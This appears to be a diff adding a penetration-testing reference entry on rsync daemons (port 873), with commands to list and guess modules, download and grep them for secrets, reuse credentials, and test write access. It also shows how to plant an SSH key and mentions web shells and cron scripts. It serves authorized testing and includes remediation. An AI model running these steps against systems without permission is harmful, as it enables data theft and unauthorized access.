@@ -1,0 +1,177 @@
+id: rsync
+name: Rsync
+button: Rsync
+ports:
+  - { port: 873, proto: tcp, default: true }
+aliases: [rsyncd, backup]
+category: file
+os: [linux, unix]
+tags: [anon, download, upload]
+summary: >
+  Backup and mirroring daemon. Modules (shares) are often open without a
+  password and full of configs, keys and dumps.
+
+about: |
+  Rsync copies and synchronises files, mostly for **backups and mirroring**. As
+  a daemon on **TCP 873** it shares folders called **modules**, sometimes
+  **without a password**. Backups are full of what you want: configs, `.ssh`
+  folders, `.env` files, database dumps and source code.
+
+  Rsync daemon accounts are separate from system users, but passwords are often
+  reused, so try every credential you have here, and rsync's passwords
+  elsewhere.
+
+how_it_works: |
+  **`protocol version 31` is not the software version.** It is the rsync
+  protocol number, so don't `searchsploit` it. The real version only shows on
+  the host (`rsync --version`); builds before 3.4.0 have memory-corruption CVEs
+  (January 2025).
+
+  **Hidden modules.** `list = false` hides a module from the listing, but it
+  still works if you know its name.
+
+  | Reply to a module name | Means |
+  |---|---|
+  | A file listing | Exists and open |
+  | `@ERROR: auth failed on module …` / password prompt | Exists, needs credentials |
+  | `@ERROR: access denied to … from …` | Exists, your IP isn't allowed |
+  | `@ERROR: Unknown module '…'` | Doesn't exist |
+
+auth_modes: [anon, creds]
+
+steps:
+  - id: scan
+    title: Scan it
+    why: Confirms rsync and lists the public modules.
+    tags: [scan]
+    tools:
+      - tool: nmap
+        commands:
+          - cmd: "sudo nmap -sV -p {{port}} --script rsync-list-modules {{target}}{{#outdir}} -oA {{outdir}}/rsync{{/outdir}}"
+    output: |
+      873/tcp open  rsync  (protocol version 31)        ← protocol number, not the version
+      | rsync-list-modules:
+      |_  dev            Dev Tools
+
+  - id: modules
+    title: List the modules
+    why: The modules are the shares. By hand, nc also tells you whether one needs a password.
+    tags: [anon]
+    tools:
+      - tool: rsync
+        commands:
+          - cmd: "rsync --contimeout=5 rsync://{{target}}{{^defaultport}}:{{port}}{{/defaultport}}/"
+          - cmd: |-
+              for m in backup backups data home public www web dev files share; do printf '%-10s ' "$m"; timeout 8 rsync --contimeout=5 --list-only "rsync://{{target}}{{^defaultport}}:{{port}}{{/defaultport}}/$m/" 2>&1 | head -n1; done
+            note: guess hidden modules (list = false)
+      - tool: nc
+        commands:
+          - cmd: "nc -nv {{target}} {{port}}"
+          - cmd: |-
+              @RSYNCD: 31.0
+              #list
+            interactive: true
+            note: "repeat the server's greeting, then #list (or a module name)"
+    output: |
+      @RSYNCD: 31.0
+      @RSYNCD: 31.0
+      #list
+      dev             Dev Tools
+      @RSYNCD: EXIT
+    read_output:
+      - "After a module name: `@RSYNCD: OK` = open, `@RSYNCD: AUTHREQD` = password required"
+
+  - id: download
+    title: Look inside, then download
+    why: List first, then pull the whole module and search it.
+    tags: [anon, download]
+    tools:
+      - tool: rsync
+        commands:
+          - cmd: "rsync -av --list-only rsync://{{^anon}}{{user}}@{{/anon}}{{target}}{{^defaultport}}:{{port}}{{/defaultport}}/{{?module}}"
+            note: list only, nothing downloaded
+          - cmd: "rsync -av rsync://{{^anon}}{{user}}@{{/anon}}{{target}}{{^defaultport}}:{{port}}{{/defaultport}}/{{?module}} ./{{?module}}"
+          - cmd: "grep -riE 'pass|key|secret|token' ./{{?module}}"
+    output: |
+      drwxr-xr-x          4,096 2026/09/19 09:12:43 .
+      -rw-r--r--            215 2026/09/19 09:12:43 secrets.yaml
+      drwx------             54 2026/09/19 09:12:43 .ssh                 ← SSH keys likely
+    read_output:
+      - "`-a` = archive (recurse, keep times), `-v` = verbose, `--list-only` = just show"
+
+  - id: auth
+    title: Modules that need a password
+    why: Daemon accounts are separate from system users, but passwords get reused.
+    tags: [login, download]
+    when: [creds]
+    tools:
+      - tool: rsync
+        commands:
+          - cmd: "rsync -av --list-only rsync://{{user}}@{{target}}{{^defaultport}}:{{port}}{{/defaultport}}/{{?module}}"
+            note: prompts for the password
+          - cmd: "printf '%s\\n' {{pass}} > rsync.pass && chmod 600 rsync.pass && rsync -av --password-file=./rsync.pass rsync://{{user}}@{{target}}/{{?module}}/ ./{{?module}}/"
+            note: non-interactive; better than RSYNC_PASSWORD, which other processes can read
+          - cmd: "rsync -av -e ssh {{user}}@{{target}}:/{{?path}}/ ./loot/"
+            note: rsync over SSH (no daemon needed)
+
+  - id: write
+    title: Test write access
+    why: A write matters only if something uses the files. Test with a harmless file first.
+    details: |
+      Work out what the module is. A **home folder** (`.ssh`, `.bashrc`) → append
+      your key to `.ssh/authorized_keys`. A **web root** → a web shell. A folder
+      used by a **root cron job or backup script** → a modified script runs as
+      root.
+    tags: [upload]
+    tools:
+      - tool: rsync
+        commands:
+          - cmd: "probe=\"rsync-write-test-$(date +%s)\"; echo 'authorized security test' > \"/tmp/$probe\"; rsync -rtv --no-perms --no-owner --no-group \"/tmp/$probe\" \"rsync://{{target}}/{{?module}}/$probe\""
+          - cmd: "ssh-keygen -t ed25519 -f rsync_key -N '' && rsync -av rsync://{{target}}/{{?module}}/.ssh/authorized_keys ./ ; cat rsync_key.pub >> authorized_keys && rsync -av authorized_keys rsync://{{target}}/{{?module}}/.ssh/"
+            note: home-folder module; appends, doesn't wipe the owner's keys
+    read_output:
+      - "`ERROR: module is read only` = not writable"
+    warnings:
+      - type: info
+        text: Write access is not code execution until a user, web server or job reads the file. Note every file you add.
+
+config_review:
+  file: /etc/rsyncd.conf
+  read: "cat /etc/rsyncd.conf; cat /etc/rsyncd.secrets 2>/dev/null; ps auxww | grep '[r]sync.*--daemon'; rsync --version | head -1"
+  rows:
+    - setting: "[module] + path = …"
+      why: Each module and the folder it really shares
+    - setting: "read only = false"
+      why: The module is writable
+    - setting: "no auth users line"
+      why: No password needed
+    - setting: "secrets file = …"
+      why: Plaintext user:password file
+    - setting: "list = false"
+      why: Hidden from the listing but reachable by name
+    - setting: "uid = root / use chroot = no"
+      why: Writes as root, not confined to the module
+    - setting: "hosts allow = …"
+      why: Who may connect; missing = anyone
+    - setting: "pre-xfer exec / post-xfer exec"
+      why: Commands run on every transfer; a writable script there = code execution
+
+report:
+  findings:
+    - Rsync modules accessible without a password
+    - Writable rsync modules
+    - Plaintext secrets file readable by normal users
+    - Unencrypted rsync daemon traffic (credentials and data in cleartext)
+  remediation: |
+    Require `auth users` on every module, set `read only = true`, restrict
+    `hosts allow`, protect the secrets file (mode 600, root-owned), and prefer
+    rsync over SSH.
+
+see_also: [nfs, ssh, smb]
+sources:
+  - { title: "HackTricks: Pentesting Rsync", url: "https://book.hacktricks.wiki/en/network-services-pentesting/873-pentesting-rsync.html" }
+  - { title: "rsyncd.conf manual", url: "https://download.samba.org/pub/rsync/rsyncd.conf.5" }
+
+seo:
+  title: "Rsync Enumeration (Port 873): List Modules, Download, Upload"
+  description: "Rsync enumeration on port 873: list modules with nc and rsync, find hidden modules, download files anonymously, and check write access for SSH keys."
